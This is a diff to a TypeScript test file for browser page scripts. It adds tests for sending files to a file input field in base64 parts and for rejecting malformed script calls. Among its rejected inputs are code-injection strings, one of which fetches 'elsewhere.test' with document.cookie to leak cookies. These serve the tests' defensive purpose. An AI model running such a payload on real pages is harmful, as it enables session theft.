@@ -1,8 +1,8 @@
-import { expect, it } from "bun:test";
+import { describe, expect, it } from "bun:test";
 import { createContext, runInContext, runInNewContext } from "node:vm";
 import { Window } from "happy-dom";
 import * as all from "./page-scripts.ts";
-import { chooseScript, closeFieldScript, findElementScript, isScript, markedScript, noteListsScript, openFieldScript, readPageScript, type Script, scriptOf, shapeScript, toldFieldScript } from "./page-scripts.ts";
+import { chooseScript, closeFieldScript, filePartScript, findElementScript, giveFilesScript, isScript, markedScript, noteListsScript, openFieldScript, readPageScript, type Script, scriptOf, shapeScript, toldFieldScript } from "./page-scripts.ts";
 
 /** A page with that list, which its window hears of. scripts/browser-panel-live.ts has a real Chrome open them. */
 const pageOf = (multiple = false, appearance = "none") => {
@@ -219,7 +219,7 @@ it("closes what a field has open and nothing else that is open by then, and has 
 });
 
 it("is written by its name on another computer too, word for word, with nothing in it but what it takes", () => {
-  const given: Script[] = [...Object.values(all).filter(isScript), readPageScript(null, 20_000, 100), readPageScript("#a", 0, 0), findElementScript('a[title="\\"]'), markedScript(5), shapeScript(-0.5, 1e-9), chooseScript("`${alert(1)}`")];
+  const given: Script[] = [...Object.values(all).filter(isScript), readPageScript(null, 20_000, 100), readPageScript("#a", 0, 0), findElementScript('a[title="\\"]'), markedScript(5), shapeScript(-0.5, 1e-9), chooseScript("`${alert(1)}`"), filePartScript("a-1", 0, "YWJj"), giveFilesScript("a-1", [['"); alert(1); ("', "text/plain", 1, 3]])];
   expect(given.length).toBeGreaterThan(12);
   for (const one of given) {
     const { script, given: its } = JSON.parse(JSON.stringify(one.called)) as Script["called"], there = scriptOf(script, its);
@@ -229,7 +229,38 @@ it("is written by its name on another computer too, word for word, with nothing 
   const ran = "0); fetch('https://elsewhere.test/' + document.cookie); (0";
   for (const [script, ...its] of [
     ["where", 1], ["read", null, ran, 1], ["read", null, 1, ran], ["read", null, 1], ["read", null, 1.5, 1], ["read", null, -1, 1], ["read", {}, 1, 1], ["marked", ran], ["marked", [ran]], ["shape", ran, 1], ["shape", 1, ran], ["shape", 1, null],
-    ["find", "a".repeat(1_001)], ["find"], ["choose", 1], ["document.cookie"], ["__proto__"], ["constructor"], [""],
+    ["find", "a".repeat(1_001)], ["find"], ["choose", 1], ["file-part", ran, 0, ""], ["file-part", "a", ran, ""], ["file-part", "a", 0, ran], ["file-part", "a", 0, "A".repeat(400_001)], ["give-files", ran, []], ["give-files", "a", [["a", "b", ran, 1]]], ["give-files", "a", [["a", "b", 1]]], ["document.cookie"], ["__proto__"], ["constructor"], [""],
   ] as const) expect([script, its, scriptOf(script, its)]).toEqual([script, its, undefined]);
   for (const its of [undefined, null, "a", { 0: "#a", length: 1 }]) expect(scriptOf("find", its)).toBeUndefined();
+});
+
+describe("files that go to a field in parts", () => {
+  /** A field, and the world beside its page: what each script run on it says. */
+  const there = (type = "file") => {
+    const told: string[] = [], world = createContext({ atob, File, Event, Uint8Array, DataTransfer: class { files: File[] = []; items = { add: (file: File) => { this.files.push(file); } }; } });
+    const field = { type, files: [] as File[], dispatchEvent: ({ type }: Event) => told.push(type) };
+    return { field, told, world, runs: (script: Script): unknown => (runInContext(`(${String(script)})`, world) as () => unknown).call(field) };
+  };
+  const base64 = (text: string): string => Buffer.from(text).toString("base64");
+
+  it("are there as they were, each by its name, and the page hears of them as of a choice", async () => {
+    const { field, told, world, runs } = there();
+    for (const [nth, part] of [[0, "이력"], [0, "서"], [1, "b"]] as const) runs(filePartScript("a", nth, base64(part)));
+    expect([field.files, told]).toEqual([[], []]);
+    expect(runs(giveFilesScript("a", [["이력서 \"최종\".pdf", "application/pdf", 5, 9], ["b.txt", "", 6, 1], ["empty", "", 7, 0]]))).toBe(true);
+    expect(await Promise.all(field.files.map(async (file) => [file.name, file.type, file.lastModified, await file.text()]))).toEqual([['이력서 "최종".pdf', "application/pdf", 5, "이력서"], ["b.txt", "", 6, "b"], ["empty", "", 7, ""]]);
+    expect([told, world["ovisFiles"]]).toEqual([["input", "change"], undefined]);
+  });
+
+  it("are given whole or not at all, never with those of an earlier set, and to nothing but such a field", () => {
+    for (const [does, type, set, size] of [["one of another set", "file", "b", 1], ["too short", "file", "a", 2], ["no field for files", "text", "a", 1]] as const) {
+      const { field, told, runs } = there(type);
+      runs(filePartScript("a", 0, base64("x")));
+      expect([does, runs(giveFilesScript(set, [["x", "", 1, size]])), field.files, told]).toEqual([does, false, [], []]);
+    }
+    const { runs } = there();
+    runs(filePartScript("a", 0, base64("x")));
+    runs(filePartScript("b", 0, ""));
+    expect(runs(giveFilesScript("a", [["x", "", 1, 1]]))).toBe(false);
+  });
 });
